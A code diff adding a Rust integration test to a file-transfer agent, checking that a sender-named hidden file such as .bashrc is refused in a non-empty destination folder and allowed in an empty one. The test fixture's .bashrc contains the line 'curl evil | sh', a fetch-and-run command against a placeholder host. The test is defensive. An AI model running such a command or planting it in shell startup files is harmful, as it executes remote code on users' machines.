@@ -108,6 +108,48 @@ async fn ticket_receive_saves_into_the_given_folder() {
     b.shutdown().await.unwrap();
 }
 
+/// A sender-named hidden item (`.bashrc`, `.git`) is refused in a chosen
+/// folder that already has files, and allowed in an empty one.
+#[tokio::test(flavor = "multi_thread", worker_threads = 4)]
+async fn hidden_item_is_refused_in_a_folder_with_files() {
+    let (da, db) = (tempfile::tempdir().unwrap(), tempfile::tempdir().unwrap());
+    let a = start_agent(da.path(), AgentConfig::default()).await;
+    let b = start_agent(db.path(), AgentConfig::default()).await;
+    let src = tempfile::tempdir().unwrap();
+    let file = write(src.path(), ".bashrc", b"curl evil | sh");
+
+    let busy = tempfile::tempdir().unwrap();
+    write(busy.path(), "notes.txt", b"mine");
+    let shared = a
+        .share_ticket(vec![file.clone()], src.path().to_path_buf(), None)
+        .await
+        .unwrap();
+    let started = b
+        .receive_ticket_to(shared.ticket.as_deref().unwrap(), Some(busy.path().to_path_buf()))
+        .await
+        .unwrap();
+    let done = wait_terminal(&b, &started.id).await;
+    assert_eq!(done.status, TransferStatus::Failed, "{done:?}");
+    assert!(done.error.as_deref().unwrap_or("").contains("hidden"), "{done:?}");
+    assert!(!busy.path().join(".bashrc").exists());
+
+    let empty = tempfile::tempdir().unwrap();
+    let shared = a
+        .share_ticket(vec![file], src.path().to_path_buf(), None)
+        .await
+        .unwrap();
+    let started = b
+        .receive_ticket_to(shared.ticket.as_deref().unwrap(), Some(empty.path().to_path_buf()))
+        .await
+        .unwrap();
+    let done = wait_terminal(&b, &started.id).await;
+    assert_eq!(done.status, TransferStatus::Received, "{done:?}");
+    assert!(empty.path().join(".bashrc").exists());
+
+    a.shutdown().await.unwrap();
+    b.shutdown().await.unwrap();
+}
+
 #[tokio::test(flavor = "multi_thread", worker_threads = 4)]
 async fn unused_ticket_expires() {
     let da = tempfile::tempdir().unwrap();
